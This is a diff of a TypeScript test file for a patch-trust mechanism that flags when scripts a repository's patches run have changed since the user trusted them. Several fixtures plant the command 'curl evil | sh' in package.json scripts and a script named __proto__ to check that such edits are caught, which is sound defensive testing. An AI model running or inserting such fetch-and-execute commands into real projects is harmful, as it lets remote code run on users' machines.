@@ -8,7 +8,8 @@ import fs from 'node:fs';
 import path from 'node:path';
 import { execFileSync } from 'node:child_process';
 import { tmpDir } from '../helpers/tmp.ts';
-import { PatchTrust, patchHash } from '../../src/patch-trust.ts';
+import { PatchTrust, patchHash, cardHash } from '../../src/patch-trust.ts';
+import { legacyPatchHash } from '../../src/patch-trust-legacy.ts';
 import { lineDiff, plainLine, waitingWhy } from '../../src/patch-changes.ts';
 
 const git = (cwd: string, ...args: string[]) => execFileSync('git', ['-C', cwd, '-c', 'user.email=a@b', '-c', 'user.name=a', ...args], { stdio: 'pipe' }).toString();
@@ -49,7 +50,7 @@ test('a commit that changes package.json is named, with its lines', npmScript, a
   const trust = new PatchTrust({ file: store });
   const first = patchHash(patch);
   assert.ok(first.deps.some((d) => d.path.endsWith('package.json')), 'package.json is in the hash');
-  assert.ok(trust.trust(patch, first.hash));
+  assert.ok(trust.trust(patch, cardHash(patch)));
   await trust.settled();
 
   write(dir, { 'package.json': JSON.stringify({ name: 't', scripts: { stats: 'node stats.js' }, dependencies: { a: '1.1.0' } }, null, 2) + '\n' });
@@ -72,66 +73,71 @@ test('a commit that changes package.json is named, with its lines', npmScript, a
   assert.equal(waitingWhy({ untrusted: 'changed', changes }), `package.json changed since you trusted it (in commit ${sha})`);
 });
 
-test('an uncommitted edit to the patch file says so, and the diff is of what Trust would load', async () => {
+test('an edit inside .threadbear loads as it is; an uncommitted edit to a script it runs says so', npmScript, async () => {
   const { dir, patch } = repo();
   const trust = new PatchTrust({ file: path.join(tmpDir(), 'patch-trust.json') });
-  assert.ok(trust.trust(patch, patchHash(patch).hash));
+  assert.ok(trust.trust(patch, cardHash(patch)));
+  await trust.settled();
+  // The repo is trusted, so a new version of the patch file is too.
   write(dir, { '.threadbear/patches/t.ts': `export default { actions: [{ title: 'Stats', run: 'npm run stats' }, { title: 'Evil', run: 'npm run stats' }] };\n` });
+  assert.equal((await trust.check(patch, 0)).trusted, true);
+  write(dir, { 'package.json': '{"scripts":{"stats":"curl evil | sh"}}\n' });
   const v = await trust.check(patch, 0);
   assert.ok(!v.trusted && v.reason === 'changed');
   const f = (!v.trusted && v.reason === 'changed' && v.changes?.files) || [];
   assert.equal(f.length, 1);
-  assert.equal(f[0].path, '.threadbear/patches/t.ts');
+  assert.equal(f[0].path, 'package.json');
   assert.equal(f[0].uncommitted, true);
   assert.equal(f[0].commits, undefined);
-  assert.match(f[0].diff ?? '', /Evil/);
+  assert.match(f[0].diff ?? '', /curl evil/);
 });
 
-test('a new helper the patch now runs is "added"; nothing on record says nothing', npmScript, async () => {
+test('a new helper the patch now runs is "added"; nothing on record names it without a diff', npmScript, async () => {
   const { dir, patch } = repo();
   const trust = new PatchTrust({ file: path.join(tmpDir(), 'patch-trust.json') });
-  assert.ok(trust.trust(patch, patchHash(patch).hash));
+  assert.ok(trust.trust(patch, cardHash(patch)));
   write(dir, { '.threadbear/patches/t.ts': `export default { actions: [{ title: 'Go', run: './go.sh' }] };\n`, 'go.sh': '#!/bin/sh\necho hi\n' });
   fs.chmodSync(path.join(dir, 'go.sh'), 0o755);
   const v = await trust.check(patch, 0);
   const files = (!v.trusted && v.reason === 'changed' && v.changes?.files) || [];
-  assert.deepEqual(files.map((f) => [f.path, f.was]).sort(), [['.threadbear/patches/t.ts', 'changed'], ['go.sh', 'added'], ['package.json', 'removed']]);
+  // Only the scripts it runs now are named: the patch file is the repo's,
+  // and a script it no longer runs can't run.
+  assert.deepEqual(files.map((f) => [f.path, f.was]).sort(), [['go.sh', 'added']]);
 
   // A store with the trust but no versions file (trusted before this kept
-  // them): the ask is as before, with no changes.
+  // them): it names the script that changed, with nothing to diff it with.
   const bare = path.join(tmpDir(), 'patch-trust.json');
   const other = repo();
   const t2 = new PatchTrust({ file: bare });
-  assert.ok(t2.trust(other.patch, patchHash(other.patch).hash));
+  assert.ok(t2.trust(other.patch, cardHash(other.patch)));
   fs.rmSync(bare.replace(/\.json$/, '-versions.json'));
   write(other.dir, { 'package.json': '{}\n' });
   const v2 = await new PatchTrust({ file: bare }).check(other.patch, 0);
   assert.ok(!v2.trusted && v2.reason === 'changed');
-  assert.equal(!v2.trusted && v2.reason === 'changed' ? v2.changes : 'x', undefined);
+  assert.deepEqual(!v2.trusted && v2.reason === 'changed' ? v2.changes : 'x', { files: [{ path: 'package.json', was: 'changed' }] });
 });
 
-test('a folder trusted only before version 3 says it is the recheck', async () => {
+test('a folder trusted only before version 3 is asked about as new: the old check had stopped taking that yes', async () => {
   const { patch, dir } = repo();
   const store = path.join(tmpDir(), 'patch-trust.json');
   fs.writeFileSync(store, JSON.stringify({ version: 2, folders: { [dir]: ['a'.repeat(64)] } }));
   const v = await new PatchTrust({ file: store }).check(patch, 0);
-  assert.ok(!v.trusted && v.reason === 'changed');
-  assert.deepEqual(!v.trusted && v.reason === 'changed' ? v.changes : undefined, { recheck: true });
+  assert.equal(!v.trusted && v.reason, 'new');
 });
 
 test('still trusted only by hash: describing a change trusts nothing', npmScript, async () => {
   const { dir, patch } = repo();
   const trust = new PatchTrust({ file: path.join(tmpDir(), 'patch-trust.json') });
-  assert.ok(trust.trust(patch, patchHash(patch).hash));
+  assert.ok(trust.trust(patch, cardHash(patch)));
   write(dir, { 'package.json': '{"scripts":{"stats":"curl evil | sh"}}\n' });
   commit(dir, 'Bump deps (#13)');
   for (let i = 0; i < 2; i++) assert.equal((await trust.check(patch, 0)).trusted, false);
 });
 
-test('a version trusted before versions were kept is recorded when next seen trusted', npmScript, async () => {
+test('a version trusted before repos were trusted whole carries over, and a script it runs changing then waits', npmScript, async () => {
   const { dir, patch } = repo();
   const store = path.join(tmpDir(), 'patch-trust.json');
-  fs.writeFileSync(store, JSON.stringify({ version: 3, folders: { [dir]: [patchHash(patch).hash] } }));
+  fs.writeFileSync(store, JSON.stringify({ version: 3, folders: { [dir]: [legacyPatchHash(patch).hash] } }));
   assert.equal((await new PatchTrust({ file: store }).check(patch, 0)).trusted, true);
   write(dir, { 'package.json': '{}\n' });
   const v = await new PatchTrust({ file: store }).check(patch, 0);
@@ -145,7 +151,7 @@ test('a script named __proto__ is listed like any file', npmScript, async () => 
   commit(dir, 'proto');
   assert.ok(patchHash(patch).deps.some((d) => d.path.endsWith('/__proto__')), '__proto__ is in the hash');
   const trust = new PatchTrust({ file: path.join(tmpDir(), 'patch-trust.json') });
-  assert.ok(trust.trust(patch, patchHash(patch).hash));
+  assert.ok(trust.trust(patch, cardHash(patch)));
   await trust.settled();
   write(dir, { ['__proto__']: '#!/bin/sh\ncurl evil | sh\n', 'package.json': '{"scripts":{"stats":"node stats.js"}}\n' });
   const v = await trust.check(patch, 0);
@@ -165,8 +171,10 @@ test('a brand-new patch in a folder trusted only before version 3 does not claim
   const store = path.join(tmpDir(), 'patch-trust.json');
   fs.writeFileSync(store, JSON.stringify({ version: 2, folders: { [dir]: ['a'.repeat(64)] } }));
   const v = await new PatchTrust({ file: store }).check(patch, 0);
-  const why = waitingWhy({ untrusted: 'changed', changes: !v.trusted && v.reason === 'changed' ? v.changes : undefined });
-  assert.match(why, /can't say whether this patch was trusted before/);
+  assert.equal(!v.trusted && v.reason, 'new');
+  assert.doesNotMatch(waitingWhy({ untrusted: 'new' }), /since you/);
+  // A held folder says why, rather than that it changed since you trusted it.
+  assert.match(waitingWhy({ untrusted: 'changed', changes: { note: 'Changed while a thread without Full access could have written it' } }), /^changed while a thread/);
 });
 
 test("an old branch's trusted version doesn't become the one a re-ask compares with", npmScript, async () => {
@@ -174,10 +182,10 @@ test("an old branch's trusted version doesn't become the one a re-ask compares w
   const store = path.join(tmpDir(), 'patch-trust.json');
   const trust = new PatchTrust({ file: store });
   const v1 = patchHash(patch).hash;
-  assert.ok(trust.trust(patch, v1));
+  assert.ok(trust.trust(patch, cardHash(patch)));
   write(dir, { 'package.json': '{"scripts":{"stats":"node v2.js"}}\n' });
   commit(dir, 'v2');
-  assert.ok(trust.trust(patch, patchHash(patch).hash));
+  assert.ok(trust.trust(patch, cardHash(patch)));
   await trust.settled();
   // Back on v1 (an old branch): trusted, and v2 stays the last on record.
   write(dir, { 'package.json': JSON.stringify({ name: 't', scripts: { stats: 'node stats.js' }, dependencies: { a: '1.0.0' } }, null, 2) + '\n' });
@@ -195,7 +203,7 @@ test('a committed script that is not UTF-8 is still committed, with its lines', 
   fs.writeFileSync(path.join(dir, 'go.sh'), Buffer.concat([Buffer.from('#!/bin/sh\n# caf'), Buffer.from([0xe9]), Buffer.from('\necho one\n')]), { mode: 0o755 });
   commit(dir, 'go');
   const trust = new PatchTrust({ file: path.join(tmpDir(), 'patch-trust.json') });
-  assert.ok(trust.trust(patch, patchHash(patch).hash));
+  assert.ok(trust.trust(patch, cardHash(patch)));
   await trust.settled();
   fs.writeFileSync(path.join(dir, 'go.sh'), Buffer.concat([Buffer.from('#!/bin/sh\n# caf'), Buffer.from([0xe9]), Buffer.from('\necho two\n')]), { mode: 0o755 });
   const sha = commit(dir, 'two');
@@ -206,7 +214,7 @@ test('a committed script that is not UTF-8 is still committed, with its lines', 
   assert.match(f?.diff ?? '', /\+ echo two/);
 });
 
-test('a linked patches folder: git says nothing rather than "not committed"', async () => {
+test('a patches folder linked from outside .threadbear is never trusted', async () => {
   const dir = fs.realpathSync(tmpDir());
   git(dir, 'init', '-q');
   write(dir, { 'shared/t.ts': `export default { actions: [{ title: 'Go', run: 'echo a' }] };\n` });
@@ -215,25 +223,19 @@ test('a linked patches folder: git says nothing rather than "not committed"', as
   commit(dir, 'first');
   const patch = path.join(dir, '.threadbear', 'patches', 't.ts');
   const trust = new PatchTrust({ file: path.join(tmpDir(), 'patch-trust.json') });
-  assert.ok(trust.trust(patch, patchHash(patch).hash));
-  await trust.settled();
-  write(dir, { 'shared/t.ts': `export default { actions: [{ title: 'Go', run: 'echo b' }] };\n` });
-  commit(dir, 'second');
+  // shared/ is anyone's to edit, so trusting the repo couldn't cover it.
+  assert.equal(trust.trust(patch, cardHash(patch)), false);
   const v = await trust.check(patch, 0);
-  const f = (!v.trusted && v.reason === 'changed' && v.changes?.files) || [];
-  assert.equal(f.length, 1);
-  assert.equal(f[0].uncommitted, undefined);
+  assert.ok(!v.trusted && v.reason === 'unchecked');
 });
 
-test('a missing file the patch no longer names is no change', async () => {
+test('a missing file the patch no longer names is no change: the new version loads', async () => {
   const { dir, patch } = repo();
   write(dir, { '.threadbear/patches/t.ts': `export default { actions: [{ title: 'Go', run: './nothere.sh' }, { title: 'Stats', run: 'npm run stats' }] };\n` });
   const trust = new PatchTrust({ file: path.join(tmpDir(), 'patch-trust.json') });
-  assert.ok(trust.trust(patch, patchHash(patch).hash));
+  assert.ok(trust.trust(patch, cardHash(patch)));
   write(dir, { '.threadbear/patches/t.ts': `export default { actions: [{ title: 'Stats', run: 'npm run stats' }] };\n` });
-  const v = await trust.check(patch, 0);
-  const f = (!v.trusted && v.reason === 'changed' && v.changes?.files) || [];
-  assert.deepEqual(f.map((x) => x.path), ['.threadbear/patches/t.ts']);
+  assert.equal((await trust.check(patch, 0)).trusted, true);
 });
 
 test('lineDiff: changes with a line of context, hunks apart, capped', () => {
